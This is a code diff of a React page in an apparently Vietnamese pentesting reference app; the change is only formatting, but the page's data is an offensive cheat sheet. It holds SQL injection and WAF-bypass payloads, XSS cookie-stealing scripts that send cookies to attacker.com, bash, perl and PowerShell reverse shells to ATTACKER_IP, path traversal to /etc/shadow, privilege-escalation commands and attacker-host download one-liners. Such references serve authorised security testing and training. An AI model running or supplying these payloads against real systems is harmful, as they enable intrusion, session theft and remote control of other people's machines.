@@ -1,7 +1,7 @@
-import { useState } from 'react';
-import { FileText, Copy, Check, Search } from 'lucide-react';
-import type { PageType } from '../App';
-import { IconMapper } from '../components/IconMapper';
+import { useState } from "react";
+import { FileText, Copy, Check, Search } from "lucide-react";
+import type { PageType } from "../App";
+import { IconMapper } from "../components/IconMapper";
 
 interface Props {
   navigate: (page: PageType) => void;
@@ -15,11 +15,11 @@ interface CheatSheet {
 
 const cheatSheets: CheatSheet[] = [
   {
-    category: 'SQL Injection Payloads',
-    icon: 'Database',
+    category: "SQL Injection Payloads",
+    icon: "Database",
     items: [
       {
-        title: 'Authentication Bypass',
+        title: "Authentication Bypass",
         content: `' OR '1'='1' --
 ' OR '1'='1' /*
 ' OR 1=1 --
@@ -32,7 +32,7 @@ admin' #
 ' UNION SELECT 1,1,1 --`,
       },
       {
-        title: 'UNION-Based',
+        title: "UNION-Based",
         content: `' ORDER BY 1--
 ' ORDER BY 2--
 ' ORDER BY 3--
@@ -43,13 +43,13 @@ admin' #
 ' UNION SELECT column_name,NULL,NULL FROM information_schema.columns WHERE table_name='users'--`,
       },
       {
-        title: 'Error-Based',
+        title: "Error-Based",
         content: `' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--
 ' AND extractvalue(1,concat(0x7e,(SELECT version())))--
 ' AND updatexml(1,concat(0x7e,(SELECT user())),1)--`,
       },
       {
-        title: 'Time-Based Blind',
+        title: "Time-Based Blind",
         content: `' OR SLEEP(5)--
 ' OR IF(1=1, SLEEP(5), 0)--
 '; WAITFOR DELAY '0:0:5'--
@@ -57,7 +57,7 @@ admin' #
 ' AND BENCHMARK(5000000,MD5('test'))--`,
       },
       {
-        title: 'WAF Bypass',
+        title: "WAF Bypass",
         content: `# Space bypass
 '/**/OR/**/1=1--
 '+OR+1=1--
@@ -75,11 +75,11 @@ CHR(39) -- single quote in Oracle/PostgreSQL`,
     ],
   },
   {
-    category: 'XSS Payloads',
-    icon: 'FileText',
+    category: "XSS Payloads",
+    icon: "FileText",
     items: [
       {
-        title: 'Basic XSS',
+        title: "Basic XSS",
         content: `<script>alert('XSS')</script>
 <script>alert(document.cookie)</script>
 <img src=x onerror="alert('XSS')">
@@ -91,7 +91,7 @@ CHR(39) -- single quote in Oracle/PostgreSQL`,
 <details open ontoggle="alert('XSS')">`,
       },
       {
-        title: 'Cookie Stealing',
+        title: "Cookie Stealing",
         content: `<script>
 new Image().src="http://attacker.com/steal?c="+document.cookie;
 </script>
@@ -103,7 +103,7 @@ fetch('http://attacker.com/steal?c='+document.cookie);
 <img src=x onerror="fetch('http://attacker.com/steal?c='+document.cookie)">`,
       },
       {
-        title: 'Filter Bypass',
+        title: "Filter Bypass",
         content: `# Case variation
 <ScRiPt>alert('XSS')</ScRiPt>
 
@@ -125,7 +125,7 @@ fetch('http://attacker.com/steal?c='+document.cookie);
 <object data="data:text/html,<script>alert(1)</script>">`,
       },
       {
-        title: 'DOM-Based XSS',
+        title: "DOM-Based XSS",
         content: `# Common sinks
 document.write()
 document.innerHTML
@@ -144,11 +144,11 @@ http://target.com/page?name=<script>alert(1)</script>`,
     ],
   },
   {
-    category: 'Command Injection',
-    icon: 'Terminal',
+    category: "Command Injection",
+    icon: "Terminal",
     items: [
       {
-        title: 'Command Separators',
+        title: "Command Separators",
         content: `; ls
 && ls
 || ls
@@ -160,7 +160,7 @@ $(ls)
 \n ls`,
       },
       {
-        title: 'Reverse Shells',
+        title: "Reverse Shells",
         content: `# Bash
 bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1
 
@@ -182,7 +182,7 @@ perl -e 'use Socket;$i="ATTACKER_IP";$p=4444;socket(S,PF_INET,SOCK_STREAM,getpro
 powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("ATTACKER_IP",4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`,
       },
       {
-        title: 'Shell Upgrade',
+        title: "Shell Upgrade",
         content: `# Python PTY
 python3 -c 'import pty;pty.spawn("/bin/bash")'
 
@@ -201,11 +201,11 @@ socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444`,
     ],
   },
   {
-    category: 'LFI/Path Traversal',
-    icon: 'Folder',
+    category: "LFI/Path Traversal",
+    icon: "Folder",
     items: [
       {
-        title: 'Basic Traversal',
+        title: "Basic Traversal",
         content: `../../../etc/passwd
 ....//....//....//etc/passwd
 ..%2f..%2f..%2fetc%2fpasswd
@@ -214,7 +214,7 @@ socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444`,
 ..\\..\\..\\etc\\passwd  (Windows)`,
       },
       {
-        title: 'Interesting Linux Files',
+        title: "Interesting Linux Files",
         content: `/etc/passwd
 /etc/shadow
 /etc/hosts
@@ -236,7 +236,7 @@ socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444`,
 /var/www/html/.env`,
       },
       {
-        title: 'PHP Wrappers',
+        title: "PHP Wrappers",
         content: `# Base64 encode source code
 php://filter/convert.base64-encode/resource=config.php
 
@@ -254,11 +254,11 @@ expect://id`,
     ],
   },
   {
-    category: 'Nmap Quick Reference',
-    icon: 'Search',
+    category: "Nmap Quick Reference",
+    icon: "Search",
     items: [
       {
-        title: 'Scan Types',
+        title: "Scan Types",
         content: `# Quick scan
 nmap -sV -sC target.com
 
@@ -287,7 +287,7 @@ nmap -sn 192.168.1.0/24
 nmap -sV --version-intensity 5 target.com`,
       },
       {
-        title: 'Useful NSE Scripts',
+        title: "Useful NSE Scripts",
         content: `# HTTP
 nmap --script=http-enum target
 nmap --script=http-headers target
@@ -310,11 +310,11 @@ nmap --script=dns-zone-transfer target`,
     ],
   },
   {
-    category: 'Privilege Escalation',
-    icon: 'Rocket',
+    category: "Privilege Escalation",
+    icon: "Rocket",
     items: [
       {
-        title: 'Linux Enumeration',
+        title: "Linux Enumeration",
         content: `# System info
 uname -a
 cat /etc/os-release
@@ -351,7 +351,7 @@ getcap -r / 2>/dev/null
 # Check kernel version then search exploit-db`,
       },
       {
-        title: 'Common PrivEsc Vectors',
+        title: "Common PrivEsc Vectors",
         content: `# SUID exploitation
 # Check GTFOBins for SUID binaries
 
@@ -383,11 +383,11 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'`,
     ],
   },
   {
-    category: 'Useful One-Liners',
-    icon: 'Zap',
+    category: "Useful One-Liners",
+    icon: "Zap",
     items: [
       {
-        title: 'File Transfer',
+        title: "File Transfer",
         content: `# Python HTTP server
 python3 -m http.server 8000
 
@@ -410,7 +410,7 @@ powershell -c "(New-Object Net.WebClient).DownloadFile('http://attacker/file','C
 powershell -c "Invoke-WebRequest http://attacker/file -OutFile C:\\temp\\file"`,
       },
       {
-        title: 'Useful Commands',
+        title: "Useful Commands",
         content: `# Find files
 find / -name "*.txt" 2>/dev/null
 find / -name "*.conf" 2>/dev/null
@@ -440,7 +440,7 @@ ssh -D 9050 user@jumpbox  # SOCKS proxy`,
 
 export function CheatSheetPage({ navigate }: Props) {
   void navigate;
-  const [search, setSearch] = useState('');
+  const [search, setSearch] = useState("");
   const [copiedId, setCopiedId] = useState<string | null>(null);
   const [selectedCategory, setSelectedCategory] = useState<string | null>(null);
 
@@ -471,14 +471,21 @@ export function CheatSheetPage({ navigate }: Props) {
           <FileText size={20} className="text-white" />
         </div>
         <div>
-          <h1 className="text-xl sm:text-2xl font-bold text-white">Cheat Sheets</h1>
-          <p className="text-xs sm:text-sm text-gray-400">Quick reference cho pentesting</p>
+          <h1 className="text-xl sm:text-2xl font-bold text-white">
+            Cheat Sheets
+          </h1>
+          <p className="text-xs sm:text-sm text-gray-400">
+            Quick reference cho pentesting
+          </p>
         </div>
       </div>
 
       {/* Search */}
       <div className="relative">
-        <Search size={16} className="absolute left-3 top-1/2 -translate-y-1/2 text-gray-500" />
+        <Search
+          size={16}
+          className="absolute left-3 top-1/2 -translate-y-1/2 text-gray-500"
+        />
         <input
           type="text"
           value={search}
@@ -492,23 +499,31 @@ export function CheatSheetPage({ navigate }: Props) {
       <div className="flex flex-wrap gap-2">
         <button
           onClick={() => setSelectedCategory(null)}
-          className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${!selectedCategory
-            ? 'bg-green-500/15 text-green-400 border border-green-500/30'
-            : 'bg-gray-800/50 text-gray-400 border border-gray-700'
-            }`}
+          className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${
+            !selectedCategory
+              ? "bg-green-500/15 text-green-400 border border-green-500/30"
+              : "bg-gray-800/50 text-gray-400 border border-gray-700"
+          }`}
         >
           Tất cả
         </button>
         {cheatSheets.map((cs) => (
           <button
             key={cs.category}
-            onClick={() => setSelectedCategory(selectedCategory === cs.category ? null : cs.category)}
-            className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${selectedCategory === cs.category
-              ? 'bg-green-500/15 text-green-400 border border-green-500/30'
-              : 'bg-gray-800/50 text-gray-400 border border-gray-700'
-              }`}
+            onClick={() =>
+              setSelectedCategory(
+                selectedCategory === cs.category ? null : cs.category
+              )
+            }
+            className={`px-3 py-1.5 rounded-lg text-xs font-medium transition-all ${
+              selectedCategory === cs.category
+                ? "bg-green-500/15 text-green-400 border border-green-500/30"
+                : "bg-gray-800/50 text-gray-400 border border-gray-700"
+            }`}
           >
-            <span className="flex items-center gap-1"><IconMapper name={cs.icon} size={16} /> {cs.category}</span>
+            <span className="flex items-center gap-1">
+              <IconMapper name={cs.icon} size={16} /> {cs.category}
+            </span>
           </button>
         ))}
       </div>
@@ -518,15 +533,21 @@ export function CheatSheetPage({ navigate }: Props) {
         {filtered.map((cs) => (
           <div key={cs.category}>
             <h2 className="flex items-center gap-2 text-lg font-bold text-white mb-4">
-              <IconMapper name={cs.icon} size={24} className="text-green-400" /> {cs.category}
+              <IconMapper name={cs.icon} size={24} className="text-green-400" />{" "}
+              {cs.category}
             </h2>
             <div className="grid grid-cols-1 lg:grid-cols-2 gap-4">
               {cs.items.map((item, idx) => {
                 const itemId = `${cs.category}-${idx}`;
                 return (
-                  <div key={idx} className="bg-[#111827] border border-gray-800/50 rounded-xl overflow-hidden">
+                  <div
+                    key={idx}
+                    className="bg-[#111827] border border-gray-800/50 rounded-xl overflow-hidden"
+                  >
                     <div className="flex items-center justify-between px-4 py-2.5 bg-gray-800/30 border-b border-gray-800/50">
-                      <h3 className="text-sm font-semibold text-gray-200">{item.title}</h3>
+                      <h3 className="text-sm font-semibold text-gray-200">
+                        {item.title}
+                      </h3>
                       <button
                         onClick={() => handleCopy(item.content, itemId)}
                         className="p-1.5 rounded-lg hover:bg-gray-700/50 transition-colors"
